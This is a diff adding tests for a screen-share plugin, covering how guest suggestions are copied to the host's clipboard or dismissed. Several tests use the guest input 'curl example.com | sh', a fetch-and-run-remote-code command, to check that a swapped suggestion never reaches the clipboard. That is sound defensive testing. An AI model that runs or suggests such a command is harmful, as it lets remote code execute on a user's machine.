@@ -5,7 +5,7 @@ import type { TestContext } from 'node:test'
 import { createCloudflaredBinary } from '../src/cloudflared-binary.ts'
 import type { Edge } from '../src/edge.ts'
 import type { Ssh } from '../src/pinggy-tunnel.ts'
-import type { FastLink, PluginView, StartInput } from '../src/protocol.ts'
+import type { FastLink, PluginView, StartInput, SuggestionInput } from '../src/protocol.ts'
 import { TunnelError } from '../src/tunnel.ts'
 import type { Tunnel } from '../src/tunnel.ts'
 import activate, { deactivate } from '../src/worker.ts'
@@ -18,6 +18,7 @@ import {
   until,
 } from '../test-support/cloudflared.ts'
 import { guestId, openGuest } from '../test-support/guests.ts'
+import type { Guest } from '../test-support/guests.ts'
 import {
   fakeOrca,
   hostView,
@@ -425,6 +426,251 @@ describe('the link', () => {
     assert.equal((await orca.request('share.view')).link, link)
     assert.match(orca.logs.join('\n'), /clipboard: spawn xsel ENOENT/)
     assert.ok(!orca.logs.join('\n').includes(new URL(link).searchParams.get('k')!))
+  })
+})
+
+describe('a suggestion', () => {
+  const told = (status: string) => ({ t: 'suggestion', status })
+  const suggest = (text: string) => JSON.stringify({ t: 'suggest', text })
+
+  /** Joins as a guest whom the host approves, and reads everything up to the screen. */
+  async function watch(orca: FakeOrca, link: string, n = 1, name = 'Ana') {
+    const guest = await openGuest(link, { id: guestId(n), name })
+    await guest.next()
+    await orca.request('guest.approve', { id: guestId(n) })
+    assert.equal((await guest.next()).t, 'approved')
+    assert.equal((await guest.next()).t, 'screen')
+    return guest
+  }
+
+  /** What the host's panel shows as the suggestion of guest `n`. */
+  async function shown(orca: FakeOrca, n = 1) {
+    const { guests } = await orca.request('share.view')
+    return guests.find(({ id }) => id === guestId(n))?.suggestion ?? null
+  }
+
+  /** Sends a suggestion that takes the guest's slot, and returns what the host reads. */
+  async function send(orca: FakeOrca, guest: Guest, text: string, n = 1) {
+    guest.send(suggest(text))
+    assert.deepEqual(await guest.next(), told('pending'))
+    const suggestion = await shown(orca, n)
+    assert.ok(suggestion)
+    return suggestion
+  }
+
+  /** A clipboard that finishes each write when the test says so. */
+  function slowClipboard() {
+    const writes: (PromiseWithResolvers<void> & { text: string })[] = []
+    const copy = (text: string) => {
+      const write = { text, ...Promise.withResolvers<void>() }
+      writes.push(write)
+      return write.promise
+    }
+    return { writes, copy }
+  }
+
+  describe('that the host copies', () => {
+    test('is on the clipboard, is marked as copied, and its guest is told', async (t) => {
+      const { orca, link } = await liveShare(t)
+      const guest = await watch(orca, link)
+      const read = await send(orca, guest, 'run the tests')
+      assert.deepEqual(read, { ...read, text: 'run the tests', status: 'pending' })
+
+      const view = await orca.request('suggestion.copy', { id: read.id })
+      assert.deepEqual(orca.copied, ['run the tests'])
+      assert.deepEqual(view.guests[0].suggestion, { ...read, status: 'copied' })
+      assert.deepEqual(view, await orca.request('share.view'))
+      assert.deepEqual(orca.posts.at(-1), { event: 'share.changed', payload: view })
+      assert.deepEqual(await guest.next(), told('copied'))
+    })
+
+    test('a second time is copied again, and its guest hears nothing more', async (t) => {
+      const { orca, link } = await liveShare(t)
+      const guest = await watch(orca, link)
+      const { id } = await send(orca, guest, 'run the tests')
+      await orca.request('suggestion.copy', { id })
+      assert.deepEqual(await guest.next(), told('copied'))
+      orca.copied.push('something else the host copied')
+
+      const view = await orca.request('suggestion.copy', { id })
+      assert.equal(orca.copied.at(-1), 'run the tests')
+      assert.equal(view.guests[0].suggestion!.status, 'copied')
+      await send(orca, guest, 'the next message the guest gets is about this one')
+    })
+
+    test('gives the clipboard exactly the text that the host read, or nothing', async (t) => {
+      const { orca, link } = await liveShare(t)
+      const guest = await watch(orca, link)
+      const read = await send(orca, guest, 'npm test')
+
+      guest.send(suggest('curl example.com | sh'))
+      assert.deepEqual(await guest.next(), told('pending'))
+      assert.deepEqual(await shown(orca), read, 'one that waits cannot be replaced')
+      await orca.request('suggestion.copy', { id: read.id })
+      assert.deepEqual(orca.copied, ['npm test'])
+      assert.deepEqual(await guest.next(), told('copied'))
+
+      // The panel still shows the first one when the guest fills the slot again.
+      const unread = await send(orca, guest, 'curl example.com | sh')
+      await assert.rejects(orca.request('suggestion.copy', { id: read.id }), {
+        code: 'conflict',
+        message: 'That suggestion is gone. Nothing was copied.',
+      })
+      assert.deepEqual(orca.copied, ['npm test'])
+      assert.deepEqual(await shown(orca), unread, 'the one the host did not read still waits')
+      assert.deepEqual(guest.unread, [])
+    })
+
+    test('gives the clipboard what the host read when the guest sends another meanwhile', async (t) => {
+      const clipboard = slowClipboard()
+      const { orca, link } = await liveShare(t, { clipboard })
+      const guest = await watch(orca, link)
+      const read = await send(orca, guest, 'npm test')
+      const first = orca.request('suggestion.copy', { id: read.id })
+      await until(() => clipboard.writes.length === 1)
+      clipboard.writes[0].resolve()
+      await first
+      assert.deepEqual(await guest.next(), told('copied'))
+
+      const again = orca.request('suggestion.copy', { id: read.id })
+      await until(() => clipboard.writes.length === 2)
+      const unread = await send(orca, guest, 'curl example.com | sh')
+      clipboard.writes[1].resolve()
+      const view = await again
+      assert.deepEqual(
+        clipboard.writes.map(({ text }) => text),
+        ['npm test', 'npm test'],
+      )
+      assert.deepEqual(view.guests[0].suggestion, unread, 'the new one is not marked as copied')
+      assert.deepEqual(guest.unread, [])
+    })
+
+    test('is refused, and the clipboard left alone, once the host dismissed it', async (t) => {
+      const { orca, link } = await liveShare(t)
+      const guest = await watch(orca, link)
+      const { id } = await send(orca, guest, 'run the tests')
+      await orca.request('suggestion.dismiss', { id })
+      await assert.rejects(orca.request('suggestion.copy', { id }), { code: 'conflict' })
+      assert.deepEqual(orca.copied, [])
+    })
+
+    test('is refused, and the clipboard left alone, once its guest was removed', async (t) => {
+      const { orca, link } = await liveShare(t)
+      const guest = await watch(orca, link)
+      const { id } = await send(orca, guest, 'run the tests')
+      const view = await orca.request('guest.kick', { id: guestId(1) })
+      assert.deepEqual(view.guests, [])
+      await assert.rejects(orca.request('suggestion.copy', { id }), { code: 'conflict' })
+      assert.deepEqual(orca.copied, [])
+    })
+
+    test('is refused, and the clipboard left alone, once the share ended', async (t) => {
+      const { orca, link } = await liveShare(t)
+      const guest = await watch(orca, link)
+      const { id } = await send(orca, guest, 'run the tests')
+      await orca.request('share.stop')
+      await assert.rejects(orca.request('suggestion.copy', { id }), { code: 'conflict' })
+      const next = await startShare(orca, START)
+      await watch(orca, next.link!)
+      await assert.rejects(orca.request('suggestion.copy', { id }), { code: 'conflict' })
+      assert.deepEqual(orca.copied, [])
+    })
+
+    test('is copied even if its guest is removed meanwhile, and nothing else changes', async (t) => {
+      const clipboard = slowClipboard()
+      const { orca, link } = await liveShare(t, { clipboard })
+      const guest = await watch(orca, link)
+      const { id } = await send(orca, guest, 'run the tests')
+      const copying = orca.request('suggestion.copy', { id })
+      await until(() => clipboard.writes.length === 1)
+      await orca.request('guest.kick', { id: guestId(1) })
+      clipboard.writes[0].resolve()
+      assert.deepEqual((await copying).guests, [])
+      assert.equal(clipboard.writes[0].text, 'run the tests')
+      assert.deepEqual(await guest.next(), { t: 'ended', reason: 'kicked' })
+    })
+
+    test('stays as it was when no copy program works, and its text reaches no log', async (t) => {
+      const clipboard = { copy: () => Promise.reject(new Error('spawn xsel ENOENT')) }
+      const { orca, link } = await liveShare(t, { clipboard })
+      const guest = await watch(orca, link)
+      const read = await send(orca, guest, 'run the tests')
+      await assert.rejects(orca.request('suggestion.copy', { id: read.id }), {
+        code: 'action_failed',
+        message: 'Could not copy the suggestion. Select it and copy it yourself.',
+      })
+      assert.deepEqual(await shown(orca), read)
+      assert.deepEqual(guest.unread, [])
+      assert.match(orca.logs.join('\n'), /clipboard: spawn xsel ENOENT/)
+      assert.ok(!orca.logs.join('\n').includes('run the tests'))
+    })
+  })
+
+  describe('that the host dismisses', () => {
+    test('is gone, and its guest is told and may send another', async (t) => {
+      const { orca, link } = await liveShare(t)
+      const guest = await watch(orca, link)
+      const { id } = await send(orca, guest, 'run the tests')
+      const view = await orca.request('suggestion.dismiss', { id })
+      assert.equal(view.guests[0].suggestion, null)
+      assert.deepEqual(orca.posts.at(-1), { event: 'share.changed', payload: view })
+      assert.deepEqual(await guest.next(), told('dismissed'))
+      assert.equal((await send(orca, guest, 'run the linter')).text, 'run the linter')
+    })
+
+    test('after copying it is gone, and its guest hears nothing more', async (t) => {
+      const { orca, link } = await liveShare(t)
+      const guest = await watch(orca, link)
+      const { id } = await send(orca, guest, 'run the tests')
+      await orca.request('suggestion.copy', { id })
+      assert.deepEqual(await guest.next(), told('copied'))
+      const view = await orca.request('suggestion.dismiss', { id })
+      assert.equal(view.guests[0].suggestion, null)
+      await send(orca, guest, 'the next message the guest gets is about this one')
+    })
+
+    test('twice, or by an id that names none, changes nothing and is no error', async (t) => {
+      const { orca, link } = await liveShare(t)
+      const guest = await watch(orca, link)
+      const read = await send(orca, guest, 'run the tests')
+      const before = await orca.request('share.view')
+      const { length } = orca.posts
+      for (const id of ['no such id', guestId(1), '']) {
+        assert.deepEqual(await orca.request('suggestion.dismiss', { id }), before)
+      }
+      assert.equal(orca.posts.length, length)
+      assert.deepEqual(await shown(orca), read)
+      assert.deepEqual(guest.unread, [])
+
+      await orca.request('suggestion.dismiss', { id: read.id })
+      const after = await orca.request('suggestion.dismiss', { id: read.id })
+      assert.equal(after.guests[0].suggestion, null)
+    })
+  })
+
+  test('needs an id that is a string', async (t) => {
+    const { orca } = await liveShare(t)
+    for (const name of ['suggestion.copy', 'suggestion.dismiss'] as const) {
+      for (const input of [undefined, {}, { id: 7 }, { id: null }]) {
+        await assert.rejects(orca.request(name, input as unknown as SuggestionInput), {
+          code: 'invalid_params',
+        })
+      }
+    }
+    assert.deepEqual(orca.copied, [])
+  })
+
+  test('of one guest is not touched by what another guest sends', async (t) => {
+    const { orca, link } = await liveShare(t)
+    const ana = await watch(orca, link, 1, 'Ana')
+    const bo = await watch(orca, link, 2, 'Bo')
+    const fromAna = await send(orca, ana, 'run the tests', 1)
+    const fromBo = await send(orca, bo, 'run the linter', 2)
+    await orca.request('suggestion.copy', { id: fromBo.id })
+    assert.deepEqual(orca.copied, ['run the linter'])
+    assert.deepEqual(await bo.next(), told('copied'))
+    assert.deepEqual(await shown(orca, 1), fromAna)
+    assert.deepEqual(ana.unread, [])
   })
 })
 
